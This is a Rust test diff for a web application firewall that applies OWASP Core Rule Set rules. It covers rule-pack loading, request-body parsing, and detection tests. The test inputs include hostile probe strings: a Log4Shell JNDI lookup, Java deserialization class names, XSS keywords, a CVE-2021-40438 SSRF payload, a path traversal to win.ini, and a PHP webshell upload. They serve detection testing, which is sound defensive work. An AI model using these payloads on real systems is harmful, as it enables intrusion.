+            pack.problems.iter().any(|p| p.contains(PACK_MANIFEST_FILE)),
+            "{:?}",
+            pack.problems
+        );
+
+        let broken = ScratchPack::new("broken");
+        broken.write("a.yaml", &one_rule);
+        broken.write("b.yaml", "rules: [ this is not: valid: yaml");
+        broken.write(
+            PACK_MANIFEST_FILE,
+            "name = \"scratch\"\ndeclared = 1\nrequest_rules = 1\nresponse_rules = 0\n",
+        );
+        let pack = OWASPCheck::from_directory(&broken.0).pack().clone();
+        assert_eq!(pack.status, RulePackStatus::Degraded);
+        assert!(
+            pack.problems.iter().any(|p| p.contains("failed to load")),
+            "{:?}",
+            pack.problems
+        );
+
+        let complete = ScratchPack::new("complete");
+        complete.write("a.yaml", &one_rule);
+        complete.write(
+            PACK_MANIFEST_FILE,
+            "name = \"scratch\"\ndeclared = 1\nrequest_rules = 1\nresponse_rules = 0\n",
+        );
+        assert_eq!(
+            OWASPCheck::from_directory(&complete.0).pack().status,
+            RulePackStatus::Complete
+        );
     }
 
     // ── B: newly supported fields ────────────────────────────────────────────
@@ -8075,7 +8370,7 @@ Content-Disposition: form-data; name=\"file\"; filename=\"shell.php\"\r\n\r\n\
     #[test]
     fn shipped_response_checks_are_inert_and_response_phase() {
         let path = Path::new(env!("CARGO_MANIFEST_DIR")).join("../../rules/modsecurity/response-checks.yaml");
-        let checker = OWASPCheck::from_file_or_default(&path);
+        let checker = OWASPCheck::from_file(&path);
         let summary = checker.load_summary();
 
         assert_eq!(summary.attempted, 12, "declared response-phase rules");
@@ -8266,9 +8561,9 @@ Content-Disposition: form-data; name=\"file\"; filename=\"shell.php\"\r\n\r\n\
     /// body with no `=` in it is one `ARGS` member whose *name* is the whole
     /// payload, which is exactly what upstream's URLENCODED processor makes of
     /// it — and that is the surface the rule reads. A body sent with no
-    /// `Content-Type` at all populates only `REQUEST_BODY`, upstream included;
-    /// that gap is CRS's, not this engine's, and pretending otherwise is what
-    /// the `XML:/*` mis-mapping used to do.
+    /// `Content-Type` at all populates only `REQUEST_BODY` upstream; here an
+    /// untyped text body is also one anonymous `ARGS_POST` member (see
+    /// `an_untyped_text_body_is_one_anonymous_parameter`).
     #[test]
     fn php_webshell_upload_is_still_detected_in_the_request_phase() {
         let checker = OWASPCheck::from_directory(&crs_dir());
@@ -8289,6 +8584,59 @@ Content-Disposition: form-data; name=\"file\"; filename=\"shell.php\"\r\n\r\n\
                 "detection must come from a request-phase rule, not the 955 response set, got {id}"
             );
         }
+    }
+
+    /// An untyped text body is one anonymous `ARGS_POST` member as well as
+    /// `REQUEST_BODY`, and the whole-body surface stands aside for the fields
+    /// that read both; a sniffed JSON document keeps its own members, a
+    /// declared type its own processor, and an untyped non-`POST` body with a
+    /// NUL byte (opaque) stays out.
+    #[test]
+    fn an_untyped_text_body_is_one_anonymous_parameter() {
+        let members = |method: &str, headers: &[(&str, &str)], body: &str| {
+            let ctx = probe(method, "/api", "", headers, body, 1);
+            let view = RequestView::new(&ctx);
+            let args: Vec<(String, String)> = view
+                .args_post()
+                .members
+                .iter()
+                .map(|arg| (arg.name.clone(), arg.value.clone()))
+                .collect();
+            (
+                args,
+                view.body_surface_applies(Surfaces(Surfaces::BODY | Surfaces::ARGS_POST)),
+            )
+        };
+        let (args, blob) = members("GET", &[], "line one\n${jndi:ldap://x/a}");
+        assert_eq!(args, [(String::new(), "line one\n${jndi:ldap://x/a}".to_owned())]);
+        assert!(!blob, "the member carries the body; the blob stands aside");
+
+        let (args, blob) = members("POST", &[], "a%20b+c");
+        assert_eq!(
+            args,
+            [(String::new(), "a b c".to_owned())],
+            "decoded as REQUEST_BODY is"
+        );
+        assert!(!blob);
+
+        let (args, blob) = members("POST", &[], r#"{"q":"x"}"#);
+        assert_eq!(
+            args,
+            [("q".to_owned(), "x".to_owned())],
+            "a sniffed document keeps its members"
+        );
+        assert!(blob);
+
+        let (args, blob) = members("POST", &[("content-type", "text/plain")], "hello");
+        assert!(args.is_empty(), "a declared type keeps its processor");
+        assert!(blob);
+
+        let (args, blob) = members("GET", &[], "bin\u{0}ary");
+        assert!(args.is_empty(), "an opaque untyped body is not a parameter");
+        assert!(blob);
+
+        let (args, _) = members("GET", &[], "");
+        assert!(args.is_empty(), "no body, no member");
     }
 
     /// A representative `pm_from_file` rule from the shipped set actually fires.
@@ -8479,6 +8827,127 @@ Content-Disposition: form-data; name=\"file\"; filename=\"shell.php\"\r\n\r\n\
                 checker.check(ctx).and_then(|d| d.rule_id)
             );
         }
+    }
+
+    /// Whether `rule` (`CRS-944100`) contributed to the verdict on `ctx`.
+    fn contributes(checker: &OWASPCheck, ctx: &RequestCtx, rule: &str) -> bool {
+        checker
+            .check(ctx)
+            .is_some_and(|hit| hit.rule_id.as_deref() == Some(rule) || hit.detail.contains(rule))
+    }
+
+    /// B04, CRS FTW 944100-11/12/15/16, 944110-11/12/15/16, 944120-6.. and
+    /// 944210-6..: a Java class name as an XML element or attribute *name* is
+    /// not a value. Upstream reads an XML body through `XML:/*` (text) and
+    /// `XML://@*` (attribute values) only and leaves `REQUEST_BODY` empty, so
+    /// the whole-body blob no longer reaches the rules that name both.
+    #[test]
+    fn xml_names_are_not_values_but_xml_values_still_are() {
+        let checker = OWASPCheck::from_directory(&crs_dir());
+        let xml = |body: &str| probe("POST", "/", "", &[("content-type", "application/xml")], body, 1);
+        for benign in [
+            "<java.lang.Runtime>foo</java.lang.Runtime>",
+            "<xml java.lang.Runtime=\"foo\"/>",
+            "<root><java.lang.ProcessBuilder x=\"1\">ok</java.lang.ProcessBuilder></root>",
+        ] {
+            for rule in ["CRS-944100", "CRS-944110", "CRS-944130"] {
+                assert!(
+                    !contributes(&checker, &xml(benign), rule),
+                    "{rule} fired on the names in {benign}"
+                );
+            }
+        }
+        // The same keywords as an element's text or an attribute's value.
+        for attack in [
+            "<xml>java.lang.Runtime</xml>",
+            "<xml attr=\"java.lang.Runtime\"/>",
+            "<xml>java.lang.ProcessBuilder</xml>",
+        ] {
+            assert!(
+                contributes(&checker, &xml(attack), "CRS-944100"),
+                "CRS-944100 missed {attack}"
+            );
+        }
+        // Not routed to the XML processor: upstream's REQUEST_BODY holds the
+        // bytes (CRS-901340 forces it), and so does the blob here.
+        let name = "<java.lang.Runtime>foo</java.lang.Runtime>";
+        assert!(contributes(
+            &checker,
+            &probe("POST", "/", "", &[], name, 1),
+            "CRS-944100"
+        ));
+        assert!(contributes(
+            &checker,
+            &probe("POST", "/", "", &[("content-type", "text/plain")], name, 1),
+            "CRS-944100"
+        ));
+        // A typed body the XML scanner could not read cleanly keeps the blob.
+        let entity = "<!DOCTYPE r [<!ENTITY e \"v\">]><java.lang.Runtime>&e;</java.lang.Runtime>";
+        assert!(contributes(&checker, &xml(entity), "CRS-944100"));
+    }
+
+    /// B04, CRS FTW 941180-7: upstream rule 941010 drops `REQUEST_FILENAME`
+    /// from the `xss-perf-disable` rules when the path holds only letters,
+    /// digits and `-./_`. Any other byte keeps it a target.
+    #[test]
+    fn a_plain_path_is_no_target_of_the_xss_keyword_rules() {
+        let checker = OWASPCheck::from_directory(&crs_dir());
+        let get = |path: &str, query: &str| probe("GET", path, query, &[], "", 1);
+        for benign in ["/get/javascript-manual/document.cookie", "/docs/window.location/A-Z_09"] {
+            assert!(!contributes(&checker, &get(benign, ""), "CRS-941180"), "{benign}");
+        }
+        for attack in [
+            "/x/document.cookie;",
+            "/x/<b>document.cookie",
+            "/x/document.cookie%3C",
+            "/x/document cookie/document.cookie",
+        ] {
+            assert!(
+                contributes(&checker, &get(attack, ""), "CRS-941180"),
+                "CRS-941180 missed {attack}"
+            );
+        }
+        // The parameters are never exempt.
+        assert!(contributes(&checker, &get("/x", "q=document.cookie"), "CRS-941180"));
+        // `path_xss` is the only spelling that is exempt: the unconditional
+        // `path` surface still reads a plain path.
+        let plain = |path: &str| RequestView::new(&get(path, "")).path_is_plain();
+        assert!(plain("/a/b.c-d_E9"));
+        assert!(!plain("/a/b c"));
+        assert!(!plain("/a/b:c"));
+        assert!(plain("/a/%2e"), "the decoded path is tested");
+    }
+
+    /// B04, CRS FTW 921240-1/2 and 930100-3: `REQUEST_URI_RAW` is the whole
+    /// request target. CVE-2021-40438's `unix:…|` lives in the query.
+    #[test]
+    fn request_uri_raw_includes_the_raw_query() {
+        let checker = OWASPCheck::from_directory(&crs_dir());
+        let get = |query: &str| probe("GET", "/", query, &[], "", 1);
+        for attack in [
+            "unix:AAAAAAAAA|http://example.com/",
+            "unix%3AAAAAAAAAA|http://example.com/",
+        ] {
+            assert!(
+                contributes(&checker, &get(attack), "CRS-921240"),
+                "CRS-921240 missed {attack}"
+            );
+        }
+        for benign in ["os=unix&pipe=a|b", "q=unix", "q=a%7Cb"] {
+            assert!(!contributes(&checker, &get(benign), "CRS-921240"), "{benign}");
+        }
+        assert!(contributes(
+            &checker,
+            &get("foo=0x2e.%000x2f0x2e.%00/WINDOWS/win.ini"),
+            "CRS-930100"
+        ));
+        let query = get("a=%41");
+        assert_eq!(RequestView::new(&query).uri_raw, "/?a=%41");
+        // No fragment, as the gateway's parser delivers none.
+        let fragment = get("lang=en#install");
+        assert_eq!(RequestView::new(&fragment).uri_raw, "/?lang=en");
+        let bare = make_ctx("GET", "/p", 0);
+        assert!(matches!(RequestView::new(&bare).uri_raw, Cow::Borrowed("/p")));
     }
 
     /// What each chained rule is actually for must still be caught — by that
@@ -12400,6 +12869,7 @@ rules:
     fn every_named_surface_is_on_the_side_it_is_read_from() {
         let head = [
             "path",
+            "path_xss",
             "path_raw",
             "query",
             "args_get",
@@ -12931,12 +13401,21 @@ rules:
     /// The engine keeps one head memo per request in its inspection state: a
     /// header phase and ten body windows through the engine test the head
     /// values as often as one evaluation does. The engine here loads the
-    /// embedded rule set (the shipped one is resolved from the working
-    /// directory), which is enough to see the memo shared.
+    /// minimal pack, selected explicitly, which is enough to see the memo
+    /// shared.
     #[tokio::test]
     async fn the_engine_shares_one_head_memo_across_a_request() {
         let db = waf_storage::Database::connect_lazy_for_tests().expect("a lazy database");
-        let engine = crate::engine::WafEngine::new(Arc::new(db), crate::engine::WafEngineConfig::default());
+        let engine = crate::engine::WafEngine::new(
+            Arc::new(db),
+            crate::engine::WafEngineConfig {
+                owasp: OwaspConfig {
+                    rule_pack: waf_common::RulePack::Minimal,
+                    ..OwaspConfig::default()
+                },
+                ..crate::engine::WafEngineConfig::default()
+            },
+        );
         let check = engine.owasp_check();
         assert!(check.rule_count() > 0);
         let ctx = ten_window_ctx("engine-memo");
